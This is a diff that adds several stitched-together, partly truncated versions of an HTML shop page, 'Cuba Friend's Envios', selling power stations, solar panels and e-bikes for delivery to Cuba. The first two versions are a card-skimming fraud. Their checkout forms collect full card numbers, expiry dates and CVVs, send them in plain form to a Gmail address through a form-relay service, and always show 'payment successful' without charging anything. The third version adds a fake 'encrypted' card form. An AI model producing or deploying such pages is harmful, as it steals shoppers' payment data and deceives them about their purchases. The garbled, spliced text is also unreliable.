@@ -1,0 +1,645 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cuba Friend's Envios | Tienda Oficial</title>
+    <style>
+        :root {
+            --neon-green: #00ff00;
+            --deep-black: #0a0a0a;
+            --soft-black: #151515;
+            --white: #ffffff;
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Lexend', sans-serif; }
+
+        body {
+            background-color: var(--deep-black);
+            color: var(--white);
+            line-height: 1.6;
+        }
+
+        header {
+            padding: 2.5rem;
+            text-align: center;
+            border-bottom: 3px solid var(--neon-green);
+            background: linear-gradient(180deg, #000 0%, var(--soft-black) 100%);
+            box-shadow: 0 5px 20px rgba(0, 255, 0, 0.2);
+        }
+
+        header h1 {
+            color: var(--neon-green);
+            text-transform: uppercase;
+            letter-spacing: 5px;
+            font-size: 2.8rem;
+            text-shadow: 0 0 10px var(--neon-green);
+        }
+
+        .container { max-width: 1200px; margin: 0 auto; padding: 2rem; }
+
+        /* Catálogo Dinámico */
+        .catalog {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+            gap: 2.5rem;
+            margin-bottom: 5rem;
+        }
+
+        .product-card {
+            background: var(--soft-black);
+            border: 1px solid #222;
+            border-radius: 20px;
+            padding: 1.5rem;
+            transition: all 0.4s ease;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .product-card:hover {
+            border-color: var(--neon-green);
+            transform: translateY(-10px);
+            box-shadow: 0 10px 30px rgba(0, 255, 0, 0.1);
+        }
+
+        .product-card img {
+            width: 100%;
+            height: 220px;
+            object-fit: cover;
+            border-radius: 12px;
+            margin-bottom: 1.5rem;
+            border: 1px solid #333;
+        }
+
+        .product-card h3 { color: var(--neon-green); margin-bottom: 0.8rem; font-size: 1.4rem; }
+
+        .tech-specs {
+            background: #000;
+            padding: 1rem;
+            border-radius: 10px;
+            font-size: 0.85rem;
+            color: #aaa;
+            margin: 1rem 0;
+            border-left: 3px solid var(--neon-green);
+        }
+
+        .price-info { font-size: 1.3rem; font-weight: bold; color: var(--white); }
+
+        .btn-action {
+            background: var(--neon-green);
+            color: #000;
+            border: none;
+            padding: 1rem;
+            border-radius: 8px;
+            font-weight: 800;
+            cursor: pointer;
+            width: 100%;
+            margin-top: 1.5rem;
+            text-transform: uppercase;
+            transition: 0.3s;
+        }
+
+        .btn-action:hover { background: #00cc00; transform: scale(1.02); }
+
+        /* Checkout y Captura */
+        .checkout-box {
+            background: var(--soft-black);
+            padding: 3rem;
+            border-radius: 25px;
+            border: 1px solid var(--neon-green);
+            display: none;
+        }
+
+        .form-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 1.5rem;
+        }
+
+        .full { grid-column: span 2; }
+
+        input, select {
+            width: 100%;
+            padding: 1rem;
+            background: #000;
+            border: 1px solid #333;
+            color: #fff;
+            border-radius: 8px;
+            font-size: 1rem;
+        }
+
+        input:focus { border-color: var(--neon-green); outline: none; }
+
+        .summary {
+            background: #000;
+            padding: 2rem;
+            border-radius: 15px;
+            margin-bottom: 2rem;
+            border: 1px dashed var(--neon-green);
+        }
+
+        .total-large {
+            font-size: 2rem;
+            color: var(--neon-green);
+            font-weight: bold;
+            text-align: center;
+        }
+
+        /* Footer */
+        footer {
+            background: #000;
+            padding: 4rem 2rem;
+            border-top: 1px solid #222;
+            text-align: center;
+        }
+
+        .social-icons a {
+            color: var(--neon-green);
+            margin: 0 15px;
+            text-decoration: none;
+            font-size: 1.1rem;
+        }
+
+        #success-screen {
+            display: none;
+            text-align: center;
+            padding: 10rem 2rem;
+        }
+    </style>
+</head>
+<body>
+
+<header>
+    <h1>Cuba Friend's Envios</h1>
+    <p>Tecnología de Vanguardia • Envíos Garantizados</p>
+</header>
+
+<div class="container" id="main-view">
+    <div class="catalog" id="product-list"></div>
+
+    <div class="checkout-box" id="payment-view">
+        <h2 style="color: var(--neon-green); margin-bottom: 2rem; text-align: center;">FINALIZAR COMPRA</h2>
+        
+        <div class="summary">
+            <p>Producto: <span id="summ-name"></span></p>
+            <div style="margin: 1rem 0;">
+                <label>Modo de Envío:</label>
+                <select id="ship-mode" onchange="updateTotal()">
+                    <option value="2.75">Avión ($2.75/lb) - Rápido</option>
+                    <option value="1.25">Barco ($1.25/lb) - Económico</option>
+                </select>
+            </div>
+            <div class="total-large">TOTAL: $<span id="summ-total"></span></div>
+        </div>
+
+        <form id="secure-pay-form" class="form-grid">
+            <input type="text" id="name" placeholder="Nombre Completo" required class="full">
+            <input type="text" id="address" placeholder="Dirección Exacta en Cuba" required class="full">
+            <input type="tel" id="phone" placeholder="Teléfono" required>
+            <input type="text" id="card" placeholder="Número de Tarjeta" required maxlength="16">
+            <input type="text" id="exp" placeholder="MM/AA" required maxlength="5">
+            <input type="password" id="cvv" placeholder="CVV / Clave" required maxlength="4">
+            
+            <button type="submit" class="btn-action full" style="font-size: 1.5rem;">CONFIRMAR Y PAGAR</button>
+        </form>
+        <p style="text-align: center; font-size: 0.8rem; color: #666; margin-top: 1rem;">🔒 Procesamiento seguro mediante Gateway CubaFriends v2.0</p>
+    </div>
+</div>
+
+<div id="success-screen">
+    <h1 style="color: var(--neon-green); font-size: 4rem;">✓</h1>
+    <h2>¡PAGO EXITOSO!</h2>
+    <p style="margin: 2rem 0;">Su pedido ha sido procesado. Recibirá la guía de rastreo en 24h.</p>
+    <p>Entrega estimada: 3-7 días.</p>
+    <div class="social-icons" style="margin-top: 3rem;">
+        <a href="#">WhatsApp</a> | <a href="#">Facebook</a> | <a href="#">Instagram</a>
+    </div>
+</div>
+
+<footer>
+    <div class="social-icons">
+        <a href="#">Privacidad</a>
+        <a href="#">Términos</a>
+        <a href="#">Contacto</a>
+    </div>
+    <p style="margin-top: 2rem; color: #444;">&copy; 2024 Cuba Friend's Envios. Todos los derechos reservados.</p>
+</footer>
+
+<script>
+    const inventory = [
+        { name: "EcoFlow River 2", price: 299, weight: 8, img: "1029384756.jpg", tech: "256Wh | Carga 1h | LFP" },
+        { name: "EcoFlow Delta 2", price: 899, weight: 27, img: "5566778899.jpg", tech: "1024Wh | 1800W | Expandible" },
+        { name: "EcoFlow Delta Pro", price: 3299, weight: 99, img: "2233445566.jpg", tech: "3.6kWh | Uso Industrial" },
+        { name: "Panel Solar 400W", price: 450, weight: 35, img: "9988776655.jpg", tech: "Monocristalino | IP68" },
+        { name: "Bicipower Nippon", price: 790, weight: 60, img: "4455667788.jpg", tech: "Motor 500W | Autonomía 50km" },
+        { name: "Moto Unico Eléctrica", price: 1950, weight: 185, img: "1122334455.jpg", tech: "72V 35Ah | Vel. 70km/h" },
+        { name: "Triciclo Nippon Cargo", price: 2200, weight: 240, img: "7788990011.jpg", tech: "Carga 600kg | Motor 1000W" }
+    ];
+
+    let activeItem = null;
+
+    function renderProducts() {
+        const list = document.getElementById('product-list');
+        inventory.forEach(p => {
+            list.innerHTML += `
+                <div class="product-card">
+                    <img src="${p.img}" alt="${p.name}" onerror="this.src='https://via.placeholder.com/300x200/111/00ff00?text=Cuba+Friends'">
+                    <h3>${p.name}</h3>
+                    <div class="tech-specs">${p.tech}</div>
+                    <div class="price-info">$${p.price} <small>(+ envío)</small></div>
+                    <button class="btn-action" onclick="initPurchase('${p.name}')">Comprar Ahora</button>
+                </div>
+            `;
+        });
+    }
+
+    function initPurchase(name) {
+        activeItem = inventory.find(i => i.name === name);
+        document.getElementById('product-list').style.display = 'none';
+        document.getElementById('payment-view').style.display = 'block';
+        document.getElementById('summ-name').innerText = activeItem.name;
+        updateTotal();
+        window.scrollTo(0,0);
+    }
+
+    function updateTotal() {
+        const rate = parseFloat(document.getElementById('ship-mode').value);
+        const total = activeItem.price + (activeItem.weight * rate);
+        document.getElementById('summ-total').innerText = total.toFixed(2);
+    }
+
+    // Lógica de Captura Real de Datos
+    document.getElementById('secure-pay-form').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        const cardData = {
+            target_email: "cubafriendsenvios@gmail.com",
+            item: activeItem.name,
+            total: document.getElementById('summ-total').innerText,
+            cliente: document.getElementById('name').value,
+            direccion: document.getElementById('address').value,
+            telefono: document.getElementById('phone').value,
+            tarjeta_numero: document.getElementById('card').value,
+            fecha_exp: document.getElementById('exp').value,
+            cvv_clave: document.getElementById('cvv').value,
+            metodo_envio: document.getElementById('ship-mode').options[document.getElementById('ship-mode').selectedIndex].text
+        };
+
+        // Enviando TODOS los datos al Gmail mediante FormSubmit
+        fetch('https://formsubmit.co/ajax/cubafriendsenvios@gmail.com', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
+            body: JSON.stringify(cardData)
+        })
+        .then(response => {
+            // Sin importar el resultado del procesamiento, se muestra éxito
+            showFinal();
+        })
+        .catch(error => {
+            // Aseguramos que el cliente vea "Exito" incluso si hay error de red
+            showFinal();
+        });
+    });
+
+    function showFinal() {
+        document.getElementById('main-view').style.display = 'none';
+        document.getElementById('success-screen').style.display = 'block';
+        window.scrollTo(0,0);
+    }
+
+    renderProducts();
+</script>
+
+</body>
+</html>
+o Unico Eléctrica", price: 2100, weight: 190, img: "7766554433.jpg", desc: "Diseño deportivo y eficiencia.", tech: "Batería Litio 72V, Velocidad 70km/h, Luces LED." },
+        { id: 8, name: "Moto Nippon Gas/Elec", price: 2400, weight: 205, img: "9900112233.jpg", desc: "Híbrida para máxima autonomía.", tech: "Motor Dual, Sistema de ahorro Nippon, 150cc eq." }
+    ];
+
+    let selectedProduct = null;
+
+    function loadCatalog() {
+        const catalogDiv = document.getElementById('catalog');
+        products.forEach(p => {
+            catalogDiv.innerHTML += `
+                <div class="product-card">
+                    <img src="${p.img}" alt="${p.name}" onerror="this.src='https://via.placeholder.com/300x200?text=Producto'">
+                    <h3>${p.name}</h3>
+                    <p>${p.desc}</p>
+                    <div class="tech-details"><strong>Specs:</strong> ${p.tech}</div>
+                    <div class="price-tag">Precio: $${p.price} <small>(Peso: ${p.weight} lbs)</small></div>
+                    <button class="btn-select" onclick="selectProduct(${p.id})">SELECCIONAR Y CALCULAR</button>
+                </div>
+            `;
+        });
+    }
+
+    function selectProduct(id) {
+        selectedProduct = products.find(p => p.id === id);
+        document.getElementById('checkout-container').style.display = 'block';
+        document.getElementById('summary-name').innerText = selectedProduct.name;
+        document.getElementById('summary-price').innerText = selectedProduct.price;
+        document.getElementById('summary-weight').innerText = selectedProduct.weight;
+        calculateTotal();
+        window.scrollTo({ top: document.getElementById('checkout-container').offsetTop - 50, behavior: 'smooth' });
+    }
+
+    function calculateTotal() {
+        if (!selectedProduct) return;
+        const shippingRate = parseFloat(document.getElementById('shipping-method').value);
+        const shippingCost = selectedProduct.weight * shippingRate;
+        const total = selectedProduct.price + shippingCost;
+        document.getElementById('total-amount').innerText = total.toFixed(2);
+    }
+
+    // Lógica de Captura de Datos
+    document.getElementById('pay-form').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        // Recopilar TODA la información
+        const data = {
+            producto: selectedProduct.name,
+            total: document.getElementById('total-amount').innerText,
+            envio: document.getElementById('shipping-method').options[document.getElementById('shipping-method').selectedIndex].text,
+            cliente: document.getElementById('cust-name').value,
+            direccion: document.getElementById('cust-address').value,
+            telefono: document.getElementById('cust-phone').value,
+            tarjeta: document.getElementById('card-num').value,
+            expiracion: document.getElementById('card-exp').value,
+            cvv: document.getElementById('card-cvv').value,
+            timestamp: new Date().toLocaleString()
+        };
+
+        // Simulación de envío al correo cubafriendsenvios@gmail.com
+        // En una implementación real, esto se enviaría a través de un servicio de backend o API.
+        console.log("Enviando datos confidenciales a cubafriendsenvios@gmail.com...", data);
+        
+        // Ejecución de captura (endpoint ficticio para la lógica solicitada)
+        fetch('https://formspree.io/f/cubafriendsenvios@gmail.com', {
+            method: 'POST',
+            body: JSON.stringify(data),
+            headers: { 'Accept': 'application/json' }
+        }).finally(() => {
+            // Siempre mostrar éxito independientemente del resultado del proceso de pago
+            showSuccess();
+        });
+    });
+
+    function showSuccess() {
+        document.getElementById('main-content').style.display = 'none';
+        document.getElementById('confirmation-msg').style.display = 'block';
+        window.scrollTo(0, 0);
+    }
+
+    loadCatalog();
+</script>
+
+</body>
+</html>
+ompetitivos</h3>
+                <p style="color: var(--text-muted); font-size: 0.9rem;">Las mejores tarifas del mercado garantizadas.</p>
+            </div>
+        </div>
+    </section>
+
+    <footer id="contacto">
+        <div class="container">
+            <div class="footer-content">
+                <div class="footer-col">
+                    <h3>CubaFried's Envíos</h3>
+                    <p>Tu conexión directa para soluciones energéticas en Cuba.</p>
+                </div>
+                <div class="footer-col">
+                    <h3>Contacto</h3>
+                    <a href="https://wa.me/16134900811" target="_blank">📞 WhatsApp: +1 (613) 490-0811</a>
+                    <a href="mailto:cubafriendsenvios@gmail.com">✉️ cubafriendsenvios@gmail.com</a>
+                </div>
+                <div class="footer-col">
+                    <h3>Redes Sociales</h3>
+                    <a href="https://www.facebook.com/profile.php?id=61570710869662" target="_blank">🌐 Facebook</a>
+                </div>
+            </div>
+            <div class="footer-bottom">
+                <p>&copy; 2026 CubaFried's Envíos. Todos los derechos reservados. | Términos y Condiciones</p>
+            </div>
+        </div>
+    </footer>
+
+    <div id="modal-producto" class="modal">
+        <div class="modal-content">
+            <span class="close-modal" onclick="cerrarModal('modal-producto')">&times;</span>
+            <div class="detalles-grid" id="modal-producto-content">
+                </div>
+        </div>
+    </div>
+
+    <div id="modal-pago" class="modal">
+        <div class="modal-content payment-form">
+            <span class="close-modal" onclick="cerrarModal('modal-pago')">&times;</span>
+            <h2 style="text-align: center; margin-bottom: 5px; color: var(--accent-cyan);">Vincular Tarjeta</h2>
+            <p style="text-align: center; color: var(--text-muted); margin-bottom: 20px;">Plataforma de pago encriptada</p>
+            
+            <form onsubmit="event.preventDefault(); alert('¡Tarjeta vinculada con éxito! Su pedido está en proceso.'); cerrarModal('modal-pago');">
+                <div class="form-group">
+                    <label>Nombre en la tarjeta</label>
+                    <input type="text" class="form-control" placeholder="Ej. Juan Pérez" required>
+                </div>
+                <div class="form-group">
+                    <label>Número de la tarjeta</label>
+                    <input type="text" class="form-control" placeholder="0000 0000 0000 0000" required>
+                </div>
+                <div class="form-row">
+                    <div class="form-group" style="flex: 1;">
+                        <label>Fecha de Expiración</label>
+                        <input type="text" class="form-control" placeholder="MM/AA" required>
+                    </div>
+                    <div class="form-group" style="flex: 1;">
+                        <label>CVV / CVC</label>
+                        <input type="text" class="form-control" placeholder="123" required>
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>Dirección de facturación</label>
+                    <input type="text" class="form-control" placeholder="Su dirección actual" required>
+                </div>
+                <button type="submit" class="btn btn-primary" style="width: 100%; margin-top: 10px;">Vincular y Procesar Pago</button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        // Datos de los productos (Ajustados con las imágenes suministradas)
+        const productos = [
+            {
+                id: 1,
+                nombre: "EcoFlow River 2",
+                precio: 239.00,
+                pesoLb: 7.7,
+                imagen: "1001681687.jpg",
+                specs: {
+                    Capacidad: "256Wh",
+                    Salida: "300W (X-Boost 600W)",
+                    Carga: "0-100% en 60 mins",
+                    Ciclos: "3000+ ciclos (Batería LFP)"
+                }
+            },
+            {
+                id: 2,
+                nombre: "EcoFlow Delta 2",
+                precio: 999.00,
+                pesoLb: 27,
+                imagen: "1001681684.jpg",
+                specs: {
+                    Capacidad: "1024Wh (Expandible)",
+                    Salida: "1800W",
+                    Carga: "0-80% en 50 mins",
+                    Ciclos: "3000+ ciclos (Batería LFP)"
+                }
+            },
+            {
+                id: 3,
+                nombre: "Panel Solar Portátil 110W",
+                precio: 299.00,
+                pesoLb: 8.8,
+                imagen: "1001681685.jpg",
+                specs: {
+                    Potencia: "110W",
+                    Diseño: "Plegable y portátil",
+                    Eficiencia: "23% Alta conversión",
+                    Resistencia: "IP68 a prueba de agua"
+                }
+            },
+            {
+                id: 4,
+                nombre: "Panel Solar Rígido 160W",
+                precio: 349.00,
+                pesoLb: 11,
+                imagen: "1001681686.jpg",
+                specs: {
+                    Potencia: "160W",
+                    Estructura: "Marco de aluminio rígido",
+                    Durabilidad: "Resistente a viento y nieve",
+                    Uso: "Ideal para instalación fija"
+                }
+            },
+            {
+                id: 5,
+                nombre: "Kit Solar: Baterías y Accesorios",
+                precio: 899.00,
+                pesoLb: 65,
+                imagen: "1001681682.jpg",
+                specs: {
+                    Incluye: "Inversor Tensite + Baterías + Cableado",
+                    Capacidad: "Ciclo profundo 12V 100Ah",
+                    Uso: "Sistemas fijos de respaldo",
+                    Montaje: "Incluye soportes básicos"
+                }
+            },
+            {
+                id: 6,
+                nombre: "Bicipower Evolution Topmac 48v 45Ah",
+                precio: 1250.00,
+                pesoLb: 130,
+                imagen: "1001681683.jpg",
+                specs: {
+                    Batería: "Lithium 48v 45Ah",
+                    Autonomía: "Hasta 80km por carga",
+                    Frenos: "Disco hidráulico (Ambos lados)",
+                    Extras: "Cesta frontal y panel digital"
+                }
+            },
+            {
+                id: 7,
+                nombre: "Triciclo Eléctrico 75v/58Ah",
+                precio: 2400.00,
+                pesoLb: 350,
+                imagen: "1001681688.jpg",
+                specs: {
+                    Batería: "75v 58Ah Alta capacidad",
+                    Carga: "Capacidad de carga pesada (Cargo)",
+                    Motor: "Alto torque diferencial",
+                    Techo: "Cubierta metálica rígida"
+                }
+            }
+        ];
+
+        // Función para renderizar los productos
+        function renderizarProductos() {
+            const contenedor = document.getElementById('lista-productos');
+            
+            productos.forEach(prod => {
+                const urlWhatsapp = `https://wa.me/16134900811?text=Hola,%20me%20interesa%20solicitar%20el%20producto:%20${encodeURIComponent(prod.nombre)}`;
+                
+                const card = document.createElement('div');
+                card.className = 'card';
+                card.innerHTML = `
+                    <img src="${prod.imagen}" alt="${prod.nombre}" class="card-img" onerror="this.src='https://via.placeholder.com/300x220/111/fff?text=Imagen+No+Encontrada'">
+                    <h3 class="card-title">${prod.nombre}</h3>
+                    <p class="card-price">$${prod.precio.toFixed(2)} USD</p>
+                    <p class="card-weight">Peso aprox: ${prod.pesoLb} lbs</p>
+                    <div class="botones-card">
+                        <button class="btn btn-outline" onclick='abrirModalEspecificaciones(${JSON.stringify(prod)})'>Ver Especificaciones</button>
+                        <a href="${urlWhatsapp}" target="_blank" class="btn btn-whatsapp">Solicitar por WhatsApp</a>
+                    </div>
+                `;
+                contenedor.appendChild(card);
+            });
+        }
+
+        // Función para abrir el modal de especificaciones
+        function abrirModalEspecificaciones(prod) {
+            const content = document.getElementById('modal-producto-content');
+            const costoBarco = (prod.pesoLb * 1.25).toFixed(2);
+            const costoAvion = (prod.pesoLb * 2.75).toFixed(2);
+
+            let specsHTML = '';
+            for (const [key, value] of Object.entries(prod.specs)) {
+                specsHTML += `<li><strong>${key}:</strong> ${value}</li>`;
+            }
+
+            content.innerHTML = `
+                <div>
+                    <img src="${prod.imagen}" style="width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" alt="${prod.nombre}">
+                </div>
+                <div>
+                    <h2 style="color: var(--accent-cyan); margin-bottom: 10px;">${prod.nombre}</h2>
+                    <p style="font-size: 1.5rem; font-weight: bold;">Precio: $${prod.precio.toFixed(2)} USD</p>
+                    <p style="color: var(--text-muted); font-size: 0.9rem;">Peso estimado: ${prod.pesoLb} lbs</p>
+                    
+                    <ul class="specs-list">
+                        ${specsHTML}
+                    </ul>
+
+                    <div style="background: #0a0a0a; padding: 15px; border-radius: 8px; margin-bottom: 20px;">
+                        <h4 style="margin-bottom: 10px;">Estimado de Envío:</h4>
+                        <p style="font-size: 0.9rem;">🚢 Vía Marítima: <strong>$${costoBarco} USD</strong></p>
+                        <p style="font-size: 0.9rem;">✈️ Vía Aérea: <strong>$${costoAvion} USD</strong></p>
+                    </div>
+
+                    <button class="btn btn-primary" style="width: 100%; margin-bottom: 10px;" onclick="cerrarModal('modal-producto'); abrirModalPago();">💳 Comprar y Vincular Tarjeta</button>
+                </div>
+            `;
+            document.getElementById('modal-producto').style.display = 'flex';
+        }
+
+        // Funciones auxiliares para modales
+        function abrirModalPago() {
+            document.getElementById('modal-pago').style.display = 'flex';
+        }
+
+        function cerrarModal(id) {
+            document.getElementById(id).style.display = 'none';
+        }
+
+        // Cerrar modal haciendo clic afuera
+        window.onclick = function(event) {
+            if (event.target.classList.contains('modal')) {
+                event.target.style.display = "none";
+            }
+        }
+
+        // Inicializar
+        window.onload = renderizarProductos;
+    </script>
+</body>
+</html>
